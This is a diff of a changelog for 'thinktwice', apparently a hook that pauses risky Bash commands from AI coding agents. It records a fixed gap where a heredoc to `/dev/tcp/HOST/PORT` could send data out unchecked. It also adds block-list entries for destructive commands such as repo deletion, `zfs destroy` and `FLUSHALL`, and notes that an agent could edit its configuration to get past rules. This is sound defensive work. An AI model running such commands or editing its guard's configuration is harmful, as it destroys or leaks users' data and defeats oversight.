@@ -54,6 +54,38 @@ Revision history for thinktwice
     `allow` runs the command only with `mayAllow`.
   - Runs on `@getty/agent-bun-runtime` 0.3.3 and its starters (Bun 1.4.5
     unchanged); the starters fix several install and runtime faults.
+  - A heredoc written to a device or system path was not checked: with
+    `cat <<'EOF' > /dev/tcp/HOST/PORT` the body went out unchecked. The
+    body is now checked whole when FILE is under `/dev`, `/proc` or `/sys`
+    (in any case), is `~user`, `//host/...` or has a `..` segment.
+  - A broken configuration file is also told to the agent when the command
+    goes on: the notice and one line saying that the fix is the user's reach
+    it as added context, so the agent tells the user and leaves
+    `thinktwice*.json` alone unless asked.
+  - `cat <<'EOF' > notes.md` (and `>> notes.md`) after the word is a plain
+    file write like `cat > notes.md <<'EOF'`: its body stays unchecked.
+  - A `commands` entry ends at a dot too: `./wipe.sh` no longer finds
+    `./wipe.sh.bak`, and `git push.` at the end of a sentence no longer
+    matches.
+  - `thinktwice rules` ends each rule with `(from <file>)`, the file the
+    rule that applies came from.
+  - `thinktwice log` and the log file name the event `blocked` when a
+    `block` rule or a handler's deny stopped the command; `denied` stays for
+    a missing acknowledgement and for text over the limit, and older
+    `denied` lines still read.
+  - When an `ask` rule matches beside an `ack` rule, the refusal says the
+    user will still be asked after the acknowledgement.
+  - More starter commands: `gh release delete`, `gh repo delete`,
+    `gh api -X DELETE`, `docker buildx build --push`, `podman push`,
+    `pnpm publish` and `gem push` (publish), `zfs destroy` and
+    `zpool destroy` (disk-wipe), `redis-cli FLUSHALL` and `dropDatabase(`
+    (db-drop), `init 0` and `telinit 6` (host-power).
+  - The thinktwice skill names `.claude/thinktwice.local.json` in the order
+    in which a file's `action` wins.
+  - The README and the skill state the limits: thinktwice is a pause, not a
+    sandbox, and an agent that may edit files can edit its configuration;
+    the skill tells an agent never to edit `thinktwice*.json` to get past a
+    rule.
 
 0.11.0    2026-12-07 22:36:30Z
   - First version: a PreToolUse hook on Bash that stops a command when one of
@@ -83,6 +115,4 @@ Revision history for thinktwice
     runtime install has worked, nothing is checked.
   - A README and a `thinktwice` skill for agents ship with the plugin: how
     to install, write rules and handlers, and what to do when a command is
-    stopped. They state the limits: thinktwice is a pause, not a sandbox,
-    and an agent that may edit files can edit its configuration; the skill
-    tells an agent never to edit `thinktwice*.json` to get past a rule.
+    stopped.
